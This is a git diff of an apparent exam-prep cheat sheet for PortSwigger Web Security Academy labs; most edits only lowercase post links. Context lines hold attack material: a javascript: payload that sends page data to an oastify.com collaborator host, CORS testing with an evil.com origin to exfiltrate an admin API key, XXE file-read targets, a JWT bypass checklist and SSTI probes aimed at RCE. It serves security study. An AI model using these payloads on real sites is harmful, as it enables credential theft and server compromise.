@@ -1603,7 +1603,7 @@ javascript:document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+documen
 
 ## Cross-Origin Resource Sharing (CORS) {#cross-origin-resource-sharing-cors}
 
-Payloads from the verified write-up ([CORS](/posts/CORS/)) plus the exam-adapted variants from the BSCP study repos. Every lab here is the same shape: a trusted origin + `Access-Control-Allow-Credentials: true` + a credentialed XHR that reads `/accountDetails` and exfiltrates the admin's `apikey`. Quick identification: add `Origin: https://evil.com` to a sensitive request (then `Origin: null`, then the target's `http://` subdomains) and look for the origin reflected back together with `Access-Control-Allow-Credentials: true`.
+Payloads from the verified write-up ([CORS](/posts/cors/)) plus the exam-adapted variants from the BSCP study repos. Every lab here is the same shape: a trusted origin + `Access-Control-Allow-Credentials: true` + a credentialed XHR that reads `/accountDetails` and exfiltrates the admin's `apikey`. Quick identification: add `Origin: https://evil.com` to a sensitive request (then `Origin: null`, then the target's `http://` subdomains) and look for the origin reflected back together with `Access-Control-Allow-Credentials: true`.
 
 ### Lab: CORS vulnerability with basic origin reflection
 
@@ -1698,7 +1698,7 @@ document.location = "http://stock.YOUR-LAB-ID.web-security-academy.net/?productI
 
 ## XML External Entity (XXE) Injection {#xml-external-entity-xxe-injection}
 
-Payloads from the verified write-up ([XXE/XML](/posts/XML/)) plus the exam-adapted variants from the BSCP study repos. The injection point in the labs is the `checkStock` XML body (`/product/stock`); the exam prize is usually `/home/carlos/secret` via an admin user-import XML form. Repo rule of thumb: scan the **whole** request (not just targeted) — Burp flags XXE in the stock-check body most of the time.
+Payloads from the verified write-up ([XXE/XML](/posts/xml/)) plus the exam-adapted variants from the BSCP study repos. The injection point in the labs is the `checkStock` XML body (`/product/stock`); the exam prize is usually `/home/carlos/secret` via an admin user-import XML form. Repo rule of thumb: scan the **whole** request (not just targeted) — Burp flags XXE in the stock-check body most of the time.
 
 ### Lab: Exploiting XXE using external entities to retrieve files
 
@@ -2958,7 +2958,7 @@ Cookie: session=<WIENER-SESSION>
 
 ## JWT {#jwt}
 
-Payloads and workflows from the verified write-up ([JWT](/posts/JWT/)) plus the JWT Editor steps from the BSCP study repos. Use the **JWT Editor** (or JSON Web Tokens) Burp extension. Universal check order: (1) signature verified? (2) `alg: none` accepted? (3) weak symmetric key? (4) `jwk` injection? (5) `jku` injection? (6) `kid` path traversal.
+Payloads and workflows from the verified write-up ([JWT](/posts/jwt/)) plus the JWT Editor steps from the BSCP study repos. Use the **JWT Editor** (or JSON Web Tokens) Burp extension. Universal check order: (1) signature verified? (2) `alg: none` accepted? (3) weak symmetric key? (4) `jwk` injection? (5) `jku` injection? (6) `kid` path traversal.
 
 ### Lab: JWT authentication bypass via unverified signature
 
@@ -3186,12 +3186,13 @@ The response leaks the admin's `passwordResetToken` → use it at `/forgot-passw
 
 ## Server-Side Template Injection (SSTI) {#ssti}
 
-Payloads from the verified write-up ([SSTI](/posts/SSTI/)) plus the engine payload lists from the BSCP study repos (botesjuan `ssti.md`, DingyShark). SSTI is a direct road to RCE and a stage-3 favorite (`/home/carlos/secret`). Identify the engine first, then pick the payload family.
+Payloads from the verified write-up ([SSTI](/posts/ssti/)) plus the engine payload lists from the BSCP study repos (botesjuan `ssti.md`, DingyShark). SSTI is a direct road to RCE and a stage-3 favorite (`/home/carlos/secret`). Identify the engine first, then pick the payload family.
 
 ### Identification probes
 
+Send the HackTricks polyglot first: {{< ssti-polyglot >}} — it combines the special characters of almost every template engine in one string, so if the input is parsed as a template it throws an error, and a verbose error often names the engine directly.
+
 ```text
-${{<%[%'"}}%\`        (polyglot — a verbose error often names the engine)
 {{7*7}}               (Jinja2/Twig/Handlebars → 49; {{7*'7'}} → 7777777 = Jinja2, 49 = Twig)
 ${7*7}                (FreeMarker/Mako → 49; a{*comment*}b renders "ab" = Smarty)
 <%= 7*7 %>            (ERB/Ruby → 49)
